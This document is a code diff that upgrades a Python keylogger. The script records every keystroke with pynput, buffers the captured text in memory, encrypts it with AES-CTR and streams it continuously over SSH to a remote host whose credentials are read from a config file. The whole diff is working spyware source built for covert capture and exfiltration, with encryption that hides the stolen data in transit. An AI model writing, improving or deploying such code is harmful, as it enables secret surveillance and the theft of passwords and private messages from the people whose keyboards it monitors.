@@ -1,65 +1,99 @@
-import subprocess
+import io
 import time
-import sys
+import threading
 import configparser
-from pathlib import Path
 from pynput import keyboard
 import paramiko
+import base64
+import os
+from cryptography.hazmat.primitives.ciphers import Cipher, algorithms, modes
 
 config = configparser.ConfigParser()
 config.read("config.txt")
 
-log_file = "keyboard_log.txt"
 remote_file = config["SSH"]["remote_file"]
-host = config["SSH"]["host"]
-username = config["SSH"]["username"]
-password = config["SSH"]["password"]
+host        = config["SSH"]["host"]
+username    = config["SSH"]["username"]
+password    = config["SSH"]["password"]
+
+key = base64.b64decode(config["ENCRYPTION"]["KEY"])
+iv  = base64.b64decode(config["ENCRYPTION"]["iv"])
+
+encryptor = Cipher(algorithms.AES(key), modes.CTR(iv)).encryptor()
 
 running = True
+buffer  = io.StringIO()
+lock    = threading.Lock()
+
 
 def on_press(key):
     global running
     if key == keyboard.Key.f12:
         running = False
-        print("It's ended.")
-    try:
-        with open(log_file, "a", encoding="utf-8") as file:
-            file.write(key.char)
-            file.flush()
-        
+        print("Ending procedure initiated.")
+        return
 
+    try:
+        ch = key.char
+        if ch is None:
+            return
     except AttributeError:
         if key == keyboard.Key.space:
-            with open(log_file, "a", encoding="utf-8") as file:
-                file.write(" ")
-                file.flush()
+            ch = " "
         elif key == keyboard.Key.enter:
-            with open(log_file, "a", encoding="utf-8") as file:
-                file.write("\n <enter pressed>")
-                file.flush()
+            ch = "\n<enter>\n"
+        else:
+            return
 
-process = None
+    with lock:
+        buffer.write(ch)
+
 listener = keyboard.Listener(on_press=on_press)
 listener.start()
 
+
 ssh = paramiko.SSHClient()
 ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-
-ssh.connect(
-    hostname=host,
-    username=username,
-    password=password
-)
-
-sftp = ssh.open_sftp()
-while(running):
-    sftp.put(log_file, remote_file)
-    print("Upload Completed.")
-    time.sleep(5)
-
-sftp.close()
-ssh.close()
-listener.stop()
-listener.join()
+ssh.connect(hostname=host, username=username, password=password)
 
 
+stdin, stdout, stderr = ssh.exec_command(f"cat >> '{remote_file}'")
+channel = stdin.channel
+
+try:
+    while running:
+        with lock:
+            data = buffer.getvalue()
+            buffer.seek(0)
+            buffer.truncate(0)
+
+        if data:
+            encrypted = encryptor.update(data.encode("utf-8"))
+            channel.sendall(encrypted)
+
+        time.sleep(0.5)
+finally:
+    print("1. closing stdin...")
+    try:
+        stdin.close()
+    except Exception as e:
+        print("stdin err:", e)
+
+    print("2. closing channel...")
+    try:
+        channel.close()
+    except Exception as e:
+        print("channel err:", e)
+
+    print("3. closing ssh...")
+    try:
+        ssh.close()
+    except Exception as e:
+        print("ssh err:", e)
+
+    print("4. stopping listener...")
+    listener.stop()
+    listener.join(timeout=2)
+
+    print("5. done. Finally.")
+    os._exit(0)
